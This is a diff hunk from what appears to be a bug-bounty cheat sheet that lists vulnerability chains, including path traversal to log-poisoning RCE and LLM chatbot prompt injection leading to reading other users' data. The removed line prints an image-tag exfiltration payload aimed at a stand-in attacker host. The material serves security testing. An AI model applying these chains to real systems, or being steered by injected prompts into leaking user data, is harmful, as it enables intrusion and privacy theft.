@@ -48,7 +48,7 @@ If you found A, immediately check these B candidates:
 | CSRF on sensitive action | XSS→CSRF = Critical | img src / form autosubmit |
 | Path traversal | LFI: /proc/self/environ or logs | Log poisoning → RCE |
 | Leaked API key in JS | Call API as that key — what can it do? | Other keys in same JS file |
-| LLM chatbot prompt injection | IDOR via chatbot (read other user's data) | Exfil chain: `<img src="attacker?d=USER_DATA">` |
+| LLM chatbot prompt injection | IDOR via chatbot (read other user's data) | Exfil chain: `<img>` |
 
 ## Common High-Value Chains
 
